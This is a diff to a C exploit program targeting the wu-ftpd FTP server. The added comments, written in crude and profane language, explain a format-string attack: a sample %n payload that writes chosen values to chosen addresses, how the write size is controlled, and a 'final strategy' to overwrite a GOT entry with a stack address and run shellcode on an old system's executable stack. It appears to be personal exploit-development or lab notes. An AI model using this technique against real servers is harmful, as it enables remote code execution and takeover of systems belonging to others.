@@ -18,7 +18,7 @@ return 1;
 int main( int argc, char *argv[] )
 {
 // modify the strings below to upload different data to the wu-ftpd process...
-char *string_to_upload = "\x90\xc8\xff\xff";
+char *string_to_upload = "mary had a little lamb";
 unsigned int addr = 0x0807216c;
 /*
 fbad8001
@@ -100,8 +100,18 @@ mov eax, edi
 
 edi is the buffer size until %hn
 (you can always put %whateverthefuckx to make buffer size what you need it to be)
+it is modulo some shit (not sure what thje mod is, for example I use 64000)
+think like this; 
+\x41\x41\x41\x41%50000$x%266$n%14000$x%267$n
+the first val is puts into 0x4141414141 50000 + 4 (why 4 ? because there are 4 bytes before %50000$x)
+think of the %whateverx as empty chars in the string, remember EDI is length of the string until the $n
+so when we do mov eax, %edi (which means move what is IN EDI register which is the size of the string into
+POINTER TO EAX.)
+think a little you will understand play around dumbass.
+
+
 eax is the first 4 bytes
-the first value is set by the 
+the first value is set by the shits
 
 can write to GOT, but GOT is non executable.
 Must first figure out the stack address, the stack is EXECUTABLE in our case because old debian.
@@ -110,7 +120,19 @@ Must first figure out the stack address, the stack is EXECUTABLE in our case bec
 FINAL STRATEGY TO FUCK THE SERVER (HARD)
 
 - overwrite address at GOT with address on stack.
+
+
+eip = the address of print
+eip = stack address
+
 - write shellcode onto the address on stack.
+
+so some address at stack will hold the shellcode to run 
+BECAUSE IN OUR CASE STACK IS WRITABLE AND EXECUTABLE,
+in newer systems you would need memory that is writable and executable,
+bc stack is not executable in newer systems.
+the GOT will put the EIP onto an address on the stack
+the eip will then exec our shellcode.
 
 
 */
